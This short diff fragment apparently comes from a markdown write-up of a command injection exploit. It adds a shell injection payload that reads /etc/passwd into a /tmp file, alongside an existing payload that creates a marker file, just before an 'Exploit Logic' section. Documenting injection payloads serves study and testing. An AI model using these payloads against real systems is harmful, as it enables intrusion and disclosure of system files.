@@ -57,6 +57,10 @@ Choco094late
 '; touch /tmp/pwned_success; #
 ```
 
+```bash
+';cat /etc/passwd>/tmp/pwned_passwd; #'
+```
+
 ## Exploit Logic:
 
 The vulnerable code constructs the command like this:
